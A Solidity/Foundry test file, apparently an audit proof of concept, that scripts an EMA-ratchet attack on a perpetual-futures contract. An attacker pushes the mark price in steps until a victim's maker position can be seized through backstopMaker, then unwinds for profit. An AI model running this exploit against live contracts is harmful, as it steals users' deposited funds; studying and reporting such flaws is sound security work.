@@ -1,0 +1,245 @@
+// SPDX-License-Identifier: GPL-3.0-or-later
+pragma solidity 0.8.30;
+
+import {Base} from "../UnitBase.sol";
+import {Perp} from "../../src/Perp.sol";
+import {console2} from "forge-std/console2.sol";
+import {SafeTransferLib} from "@solady/src/utils/SafeTransferLib.sol";
+import {TickMath} from "@uniswap/v4-core/src/libraries/TickMath.sol";
+import {LiquidityAmounts as LiqAmts} from "@uniswap/v4-core/test/utils/LiquidityAmounts.sol";
+import {FixedPointMathLib} from "@solady/src/utils/FixedPointMathLib.sol";
+import "../../src/libraries/Constants.sol";
+import "../../src/libraries/Structs.sol";
+import "../../src/libraries/Errors.sol";
+
+contract EmaRatchetMaker is Base {
+    using SafeTransferLib for address;
+    using FixedPointMathLib for *;
+
+    Perp public perp;
+    address public ATTACKER = makeAddr("ATTACKER");
+    address public VICTIM = makeAddr("VICTIM");
+
+    // victim: narrow range around spot (~$50), 100% collateralised
+    int24 constant V_LOWER = 39090;
+    int24 constant V_UPPER = 39150;
+    uint128 constant V_LIQ = 4_710_000_000;
+    uint128 constant V_MARGIN = 101e6;
+
+    // attacker sliver: starts exactly at victim's upper tick (no dead zone), runs far above
+    int24 constant A_LOWER = 39150;
+    int24 constant A_UPPER = 45000;
+    uint128 constant A_LIQ = 2_000_000;
+    uint128 constant A_MARGIN = 20e6;
+
+    uint256 emaSlot;
+    uint256 public dealtToAttacker;
+
+    function setUp() public override {
+        super.setUp();
+        perp = Perp(
+            PERP_FACTORY.createPerp(PERP_OWNER, PERP_NAME, PERP_SYMBOL, PERP_TOKEN_URI, modules, EMA_WINDOW, PERP_SALT)
+        );
+        emaSlot = findEmaSlot();
+    }
+
+    function findEmaSlot() internal view returns (uint256) {
+        bytes32 want = bytes32((INITIAL_INDEX << 128) | INITIAL_INDEX);
+        for (uint256 i; i < 40; ++i) {
+            if (vm.load(address(perp), bytes32(i)) == want) return i;
+        }
+        revert("ema slot not found");
+    }
+
+    function emas() internal view returns (uint256 emaAmm, uint256 emaIdx) {
+        uint256 w = uint256(vm.load(address(perp), bytes32(emaSlot)));
+        emaAmm = uint128(w);
+        emaIdx = uint128(w >> 128);
+    }
+
+    function fund(address who, uint128 amt) internal {
+        if (who == ATTACKER) dealtToAttacker += amt;
+        deal(USDC, who, USDC.balanceOf(who) + amt);
+        vm.prank(who);
+        USDC.safeApprove(address(perp), type(uint256).max);
+    }
+
+    function markNow() internal view returns (uint256) {
+        (,, uint256 ammPrice,) = perp.poolState();
+        (uint256 ea, uint256 ei) = emas();
+        return PRICING.fairPrice(ammPrice, identityBeacon.index(), ea, ei);
+    }
+
+    /// @dev replicates PerpLogic.valPnl for a maker (ignores unsettled time fees)
+    function makerRatio(uint256 posId) internal view returns (uint256 ratioE6, uint256 val, int256 equity) {
+        Position memory pos = perp.positions(posId);
+        Maker memory mk = perp.makerDetails(posId);
+        (, uint160 sqrtP,,) = perp.poolState();
+        uint256 mark = markNow();
+        (uint256 perps, uint256 usd) =
+            LiqAmts.getAmountsForLiquidity(sqrtP, TickMath.getSqrtPriceAtTick(mk.tickLower), TickMath.getSqrtPriceAtTick(mk.tickUpper), mk.liquidity);
+        val = perps.fullMulDivN(mark, Q96_RES) + usd;
+        int256 residual = int256(pos.delta.amount0()) * int256(mark) / int256(Q96) + int256(pos.delta.amount1());
+        equity = int256(uint256(pos.margin)) + int256(val) + residual;
+        ratioE6 = equity <= 0 ? 0 : uint256(equity) * 1e6 / (val + 1);
+    }
+
+    function spot() internal view returns (uint256 p) {
+        (,, p,) = perp.poolState();
+        p = p * 1e6 / Q96;
+    }
+
+    function test_emaRatchetMakerSeizure() public {
+        // ---- victim opens a fresh ~100% collateralised narrow maker
+        fund(VICTIM, V_MARGIN);
+        vm.prank(VICTIM);
+        uint256 vPos = perp.openMaker(
+            OpenMakerParams({
+                holder: VICTIM,
+                margin: V_MARGIN,
+                tickLower: V_LOWER,
+                tickUpper: V_UPPER,
+                liquidity: V_LIQ,
+                maxAmt0In: MAX_AMT0_IN,
+                maxAmt1In: MAX_AMT1_IN
+            })
+        );
+        (uint256 r0, uint256 val0,) = makerRatio(vPos);
+        console2.log("victim ratio at open (1e6)", r0);
+        console2.log("victim val at open", val0);
+
+        // ---- attacker parks a tiny sliver of its own liquidity above the victim's range
+        fund(ATTACKER, A_MARGIN);
+        vm.prank(ATTACKER);
+        perp.openMaker(
+            OpenMakerParams({
+                holder: ATTACKER,
+                margin: A_MARGIN,
+                tickLower: A_LOWER,
+                tickUpper: A_UPPER,
+                liquidity: A_LIQ,
+                maxAmt0In: MAX_AMT0_IN,
+                maxAmt1In: MAX_AMT1_IN
+            })
+        );
+
+        // ---- attacker opens the long that eats the victim's inventory
+        fund(ATTACKER, 300e6);
+        vm.prank(ATTACKER);
+        uint256 aPos = perp.openTaker(
+            OpenTakerParams({holder: ATTACKER, margin: 300e6, perpDelta: 900_000, amt1Limit: MAX_AMT1_IN})
+        );
+        console2.log("spot after initial push (1e6)", spot());
+        (uint256 r1,,) = makerRatio(vPos);
+        console2.log("victim ratio after transient push", r1);
+
+        // ---- ratchet: small buy every 60s, held at a premium the EMA chases
+        uint256 liquidatableAt;
+        uint256 backstopAt;
+        uint256 ts = block.timestamp;
+        for (uint256 i; i < 400; ++i) {
+            ts += 60;
+            vm.warp(ts);
+            vm.prank(ATTACKER);
+            perp.adjustTaker(
+                AdjustTakerParams({posId: aPos, marginDelta: 0, perpDelta: 400, amt1Limit: MAX_AMT1_IN})
+            );
+            (uint256 r,,) = makerRatio(vPos);
+            if (liquidatableAt == 0 && r < 0.9e6) liquidatableAt = i;
+            if (r < 0.82e6) {
+                fund(ATTACKER, 40e6);
+                uint256 bal = USDC.balanceOf(ATTACKER);
+                vm.prank(ATTACKER);
+                try perp.backstopMaker(vPos, 40e6, ATTACKER) {
+                    backstopAt = i;
+                    console2.log("BACKSTOP SUCCEEDED at iteration", i);
+                    console2.log("  usdc spent", bal - USDC.balanceOf(ATTACKER));
+                    console2.log("  new owner is attacker", perp.ownerOf(vPos) == ATTACKER);
+                    console2.log("  spot", spot());
+                    console2.log("  mark", markNow() * 1e6 / Q96);
+                    console2.log("  elapsed seconds", ts - 1);
+                    break;
+                } catch {}
+            }
+            if (i % 200 == 0) {
+                (uint256 ea,) = emas();
+                console2.log("i", i);
+                console2.log("  spot", spot());
+                console2.log("  ema ", ea * 1e6 / Q96);
+                console2.log("  mark", markNow() * 1e6 / Q96);
+                console2.log("  victim ratio", r);
+                console2.log("  lastTouch", uint256(perp.rates().lastTouch));
+                console2.log("  now      ", block.timestamp);
+            }
+        }
+
+        console2.log("liquidatable at iteration", liquidatableAt);
+        console2.log("backstoppable at iteration", backstopAt);
+        console2.log("final spot", spot());
+        console2.log("final mark", markNow() * 1e6 / Q96);
+        (uint256 rf, uint256 valf, int256 eqf) = makerRatio(vPos);
+        console2.log("final victim ratio", rf);
+        console2.log("final victim val", valf);
+        console2.logInt(eqf);
+
+        rf; valf; eqf;
+        require(backstopAt != 0, "never reached backstop threshold");
+
+        // ================= UNWIND =================
+        // attacker now owns BOTH legs. walk the price back down to ~50 and cash out.
+        uint256 spentTotal = 101e6 * 0 + 20e6 + 300e6 + 40e6; // sliver + long margin + backstop
+        console2.log("attacker USDC put in (sliver+long+backstop)", spentTotal);
+
+        int256 remaining = int256(perp.positions(aPos).delta.amount0());
+        console2.log("attacker long size");
+        console2.logInt(remaining);
+
+        for (uint256 j; j < 900; ++j) {
+            ts += 60;
+            vm.warp(ts);
+            (, uint160 sqrtP,, uint128 liq) = perp.poolState();
+            if (spot() <= 50_100_000) break;
+            uint160 sqrtT = uint160(uint256(sqrtP) * 9970 / 10000);
+            uint256 amt = FixedPointMathLib.fullMulDiv(uint256(liq), uint256(sqrtP - sqrtT) << 96, uint256(sqrtP) * uint256(sqrtT));
+            if (amt == 0) amt = 1;
+            if (int256(amt) > remaining) amt = uint256(remaining);
+            remaining -= int256(amt);
+            vm.prank(ATTACKER);
+            try perp.adjustTaker(AdjustTakerParams({posId: aPos, marginDelta: 0, perpDelta: -int256(amt), amt1Limit: 0})) {}
+            catch (bytes memory err) {
+                console2.log("down-leg revert at j", j);
+                console2.logBytes(err);
+                break;
+            }
+            if (j % 50 == 0) { console2.log("j", j); console2.log("  spot", spot()); }
+        }
+        console2.log("spot after unwind", spot());
+        console2.log("mark after unwind", markNow() * 1e6 / Q96);
+
+        // attacker supplies its own short capacity so the residual dust can convert
+        fund(ATTACKER, 10e6);
+        vm.prank(ATTACKER);
+        perp.openMaker(OpenMakerParams({holder: ATTACKER, margin: 10e6, tickLower: 36870, tickUpper: 39060,
+            liquidity: 1_000_000, maxAmt0In: MAX_AMT0_IN, maxAmt1In: MAX_AMT1_IN}));
+
+        // close the seized maker
+        vm.prank(ATTACKER);
+        try perp.adjustMaker(AdjustMakerParams({posId: vPos, marginDelta: 0, liquidityDelta: -int128(V_LIQ), amt0Limit: 0, amt1Limit: 0})) {
+            console2.log("seized maker closed/converted ok");
+        } catch (bytes memory err) { console2.log("maker close revert"); console2.logBytes(err); }
+
+        // fully exit whatever is left
+        Position memory seized = perp.positions(vPos);
+        if (seized.delta.amount0() != 0) {
+            vm.prank(ATTACKER);
+            try perp.adjustTaker(AdjustTakerParams({posId: vPos, marginDelta: 0, perpDelta: -int256(seized.delta.amount0()), amt1Limit: seized.delta.amount0() > 0 ? 0 : MAX_AMT1_IN})) {
+                console2.log("seized residual taker closed");
+            } catch (bytes memory e2) { console2.log("residual close revert"); console2.logBytes(e2); }
+        }
+        console2.log("ATTACKER dealt in total", dealtToAttacker);
+        console2.log("ATTACKER final usdc", USDC.balanceOf(ATTACKER));
+        console2.log("VICTIM final usdc (had 101e6 margin)", USDC.balanceOf(VICTIM));
+        console2.log("attacker net (final - dealt)");
+        console2.logInt(int256(USDC.balanceOf(ATTACKER)) - int256(dealtToAttacker));
+    }
+}
